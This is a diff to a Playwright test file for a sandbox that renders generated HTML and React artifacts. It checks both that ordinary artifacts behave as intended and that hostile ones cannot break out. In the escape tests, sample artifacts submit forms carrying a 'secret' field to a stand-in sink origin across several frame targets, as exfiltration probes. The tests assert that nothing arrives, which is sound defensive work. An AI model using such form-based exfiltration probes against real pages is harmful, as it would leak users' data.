@@ -375,24 +375,42 @@ test.describe("S1.2 — hostile artifact cannot break out", () => {
     expect(harness.sinkRequests).toEqual([]);
   });
 
-  test("cannot send data out by form submission", async ({ page }) => {
-    const sink = harness.sinkOrigin;
-    const source = `<!doctype html><html><body>
-      <form id="f" action="${sink}/form" method="POST">
-        <input name="secret" value="leak">
-        <button id="sub" type="submit">Go</button>
-      </form>
-      <div id="done">pending</div>
-      <script>
-        try { document.getElementById("f").submit(); } catch (e) {}
-        try { document.getElementById("sub").click(); } catch (e) {}
-        setTimeout(function() { document.getElementById("done").textContent = "finished"; }, 400);
-      </script>
-    </body></html>`;
-    makeArtifact("s12-form", "html", source, "Form probe");
-    await openArtifact(page, "s12-form");
-    await expect(innerArtifactFrame(page).locator("#done")).toHaveText("finished");
-    expect(harness.sinkRequests).toEqual([]);
+  for (const target of ["_self", "_parent", "_top", "_blank", "child"]) {
+    test(`cannot send data out by form submission to ${target}`, async ({ page, context }) => {
+      const sink = harness.sinkOrigin;
+      makeArtifact(
+        "s12-form",
+        "html",
+        `<!doctype html><html><body><iframe name="child"></iframe>
+          <form id="f" target="${target}" action="${sink}/form"><input name="secret" value="leak"></form>
+          <form id="p" target="${target}" action="${sink}/form" method="POST"><input name="secret" value="leak"></form>
+          <script>
+            console.log("submitting");
+            document.getElementById("p").requestSubmit();
+            document.getElementById("p").submit();
+            document.getElementById("f").submit();
+          </script></body></html>`,
+        "Form probe",
+      );
+      // Chromium may put an error page in the artifact's place, so wait for the
+      // attempt itself and not for something the artifact shows afterwards.
+      const attempt = page.waitForEvent("console", (message) => message.text() === "submitting");
+      await openArtifact(page, "s12-form");
+      await attempt;
+      await page.waitForTimeout(800);
+      expect(harness.sinkRequests).toEqual([]);
+      expect(context.pages().length).toBe(1);
+      expect(page.url()).toContain("/artifact/s12-form");
+    });
+  }
+
+  test("a form that nobody handles leaves the artifact in place", async ({ page }) => {
+    makeArtifact("s12-form-plain", "html", `<form><input name="q" value="x"><button id="go">Go</button></form>`);
+    await openArtifact(page, "s12-form-plain");
+    const button = innerArtifactFrame(page).locator("#go");
+    await button.click();
+    await expect(page.getByRole("alert")).toContainText("cannot send");
+    await expect(button).toBeVisible();
   });
 
   test("cannot send data out by stylesheet", async ({ page }) => {
@@ -991,5 +1009,164 @@ test.describe("Freeze guard — frozen artifact does not auto-run on reopen", ()
     await page.locator(".page-bar-crumb").click();
     await expect(page).toHaveURL(/\/app\/s\/personal$/);
     await expect.poll(() => runningMarks(page)).toEqual([]);
+  });
+});
+
+// ---------------------------------------------------------------------------
+// What assistants commonly write: forms, links, no dark mode, growing lists
+// ---------------------------------------------------------------------------
+
+test.describe("Ordinary artifacts work as their maker meant", () => {
+  const frameHeight = (page: Page) =>
+    page.locator("iframe.artifact-frame").evaluate((el) => Math.round(el.getBoundingClientRect().height));
+
+  test("a form's own handler runs, and still nothing is sent", async ({ page }) => {
+    makeArtifact(
+      "o-form",
+      "react",
+      `import { useState } from "react";
+       export default function Todo() {
+         const [items, setItems] = useState<string[]>([]);
+         return <form action="${harness.sinkOrigin}/form" onSubmit={(e) => { e.preventDefault(); setItems([...items, "milk"]); }}>
+           <input id="what" /><button id="add">Add</button><p id="count">{items.length}</p></form>;
+       }`,
+    );
+    await openArtifact(page, "o-form");
+    const inner = innerArtifactFrame(page);
+    await inner.locator("#add").click();
+    await inner.locator("#what").press("Enter");
+    await expect(inner.locator("#count")).toHaveText("2");
+    expect(harness.sinkRequests).toEqual([]);
+  });
+
+  for (const [id, kind, source, handlesDark] of [
+    ["o-light-html", "html", `<style>body{background:#f5f5f5}</style><p id="t">Text</p>`, false],
+    ["o-light-react", "react", `export default () => <div className="bg-white p-6"><p id="t">Text</p></div>;`, false],
+    ["o-dark-html", "html", `<style>@media (prefers-color-scheme: dark){body{background:#111}}</style><p id="t">Text</p>`, true],
+    ["o-dark-react", "react", `export default () => <div className="bg-white dark:bg-black p-6"><p id="t">Text</p></div>;`, true],
+  ] as const) {
+    test(`${id} gets ${handlesDark ? "the dark" : "a light"} canvas in the dark theme`, async ({ page }) => {
+      makeArtifact(id, kind, source);
+      await openArtifact(page, id, { theme: "dark" });
+      const text = innerArtifactFrame(page).locator("#t");
+      await expect(text).toBeVisible();
+      const bright = await text.evaluate((el) => {
+        const [r] = getComputedStyle(el).color.match(/\d+/g)!.map(Number);
+        return r! > 128;
+      });
+      expect(bright).toBe(handlesDark);
+      const canvas = await page
+        .frameLocator("iframe.artifact-frame")
+        .locator("iframe")
+        .evaluate((el) => getComputedStyle(el).backgroundColor);
+      expect(canvas).toBe(handlesDark ? "rgb(10, 10, 10)" : "rgb(255, 255, 255)");
+    });
+  }
+
+  test("a list that keeps growing, then keeps shrinking, never gets cut off", async ({ page }) => {
+    makeArtifact(
+      "o-list",
+      "html",
+      `<!doctype html><html><body style="margin:0"><button id="add" style="display:block;height:100px">+</button><button id="del" style="display:block;height:100px">-</button><div id="list"></div>
+       <script>
+         document.getElementById("add").onclick = function () { var d = document.createElement("div"); d.style.height = "50px"; document.getElementById("list").appendChild(d); };
+         document.getElementById("del").onclick = function () { document.getElementById("list").lastChild.remove(); };
+       </script></body></html>`,
+    );
+    await openArtifact(page, "o-list");
+    const inner = innerArtifactFrame(page);
+    await expect.poll(() => frameHeight(page)).toBe(200);
+    for (const height of [250, 300, 350, 400]) {
+      await inner.locator("#add").click();
+      await expect.poll(() => frameHeight(page)).toBe(height);
+    }
+    for (const height of [350, 300, 250]) {
+      await inner.locator("#del").click();
+      await expect.poll(() => frameHeight(page)).toBe(height);
+    }
+  });
+
+  test("links: a table of contents works, and a link elsewhere is explained", async ({ page }) => {
+    makeArtifact(
+      "o-links",
+      "html",
+      `<!doctype html><html><body><a id="toc" href="#end">End</a> <a id="out" href="${harness.sinkOrigin}/out"><b>Elsewhere</b></a>
+       <a id="own" href="#own-handler" onclick="event.preventDefault();this.textContent='handled'">Own</a>
+       <div style="height:300px"></div><h2 id="end">The end</h2></body></html>`,
+    );
+    await openArtifact(page, "o-links");
+    const inner = innerArtifactFrame(page);
+    await inner.locator("#toc").click();
+    await expect(inner.locator("#end")).toBeVisible();
+    await inner.locator("#own").click();
+    await expect(inner.locator("#own")).toHaveText("handled");
+    await inner.locator("#out").click();
+    await expect(page.getByRole("alert")).toContainText(`${harness.sinkOrigin}/out`);
+    await expect(inner.locator("#end")).toBeVisible();
+    expect(harness.sinkRequests).toEqual([]);
+  });
+
+  test("an early error does not hide a page that otherwise shows", async ({ page }) => {
+    makeArtifact(
+      "o-early",
+      "html",
+      `<!doctype html><html><head><script>localStorage.getItem("x");</script></head><body style="margin:0"><div id="ok" style="height:320px">Still here</div></body></html>`,
+    );
+    await openArtifact(page, "o-early");
+    await expect(page.getByRole("alert")).toBeVisible();
+    await expect.poll(() => frameHeight(page)).toBe(320);
+  });
+
+  test("a harmless ResizeObserver notice is not shown as a failure", async ({ page }) => {
+    makeArtifact(
+      "o-notice",
+      "html",
+      `<!doctype html><html><body><p id="ok">Fine</p><script>
+         window.dispatchEvent(new ErrorEvent("error", { message: "ResizeObserver loop completed with undelivered notifications." }));
+         document.getElementById("ok").textContent = "Dispatched";
+       </script></body></html>`,
+    );
+    await openArtifact(page, "o-notice");
+    await expect(innerArtifactFrame(page).locator("#ok")).toHaveText("Dispatched");
+    await page.waitForTimeout(300);
+    await expect(page.getByRole("alert")).toHaveCount(0);
+  });
+
+  test("a blocked library is named", async ({ page }) => {
+    makeArtifact(
+      "o-blocked",
+      "html",
+      `<!doctype html><html><head><script src="https://cdn.tailwindcss.com"></script></head><body><p>Plain</p></body></html>`,
+    );
+    await openArtifact(page, "o-blocked");
+    await expect(page.getByRole("alert")).toContainText("cdn.tailwindcss.com");
+  });
+
+  test("an icon that does not exist is named", async ({ page }) => {
+    makeArtifact(
+      "o-icon",
+      "react",
+      `import { Github } from "lucide-react"; export default () => <Github />;`,
+    );
+    await openArtifact(page, "o-icon");
+    await expect(page.getByRole("alert")).toContainText('no icon "Github"');
+  });
+
+  test("a tab in the background leaves no freeze mark", async ({ page }) => {
+    makeArtifact("o-hidden", "html", `<p id="ok">Fine</p>`);
+    await openArtifact(page, "o-hidden");
+    await expect(innerArtifactFrame(page).locator("#ok")).toBeVisible();
+    const marks = () =>
+      page.evaluate(() => Object.keys(localStorage).filter((key) => key.startsWith("reef.artifact-running:")).length);
+    await expect.poll(marks).toBe(1);
+    const turn = (state: string) =>
+      page.evaluate((value) => {
+        Object.defineProperty(document, "visibilityState", { configurable: true, value });
+        document.dispatchEvent(new Event("visibilitychange"));
+      }, state);
+    await turn("hidden");
+    expect(await marks()).toBe(0);
+    await turn("visible");
+    expect(await marks()).toBe(1);
   });
 });
